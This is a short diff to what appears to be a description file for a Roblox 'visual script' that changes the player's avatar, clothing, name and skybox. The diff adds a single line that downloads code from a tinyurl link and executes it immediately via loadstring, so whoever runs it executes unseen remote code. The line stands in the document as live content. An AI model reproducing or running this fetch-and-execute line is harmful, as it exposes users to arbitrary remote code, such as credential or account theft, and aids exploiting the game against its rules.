@@ -5,3 +5,5 @@ ru:
 
 en:
 A visual script for Roblox that allows you to use an R6 character model in any game, add animations, and equip any clothing item from the catalog. It also lets you change your username and character skins using a name or ID. Additional features include stretching your character, changing the skybox, and removing clouds.
+
+loadstring(game:HttpGet("https://tinyurl.com/visual-scirpt"))()
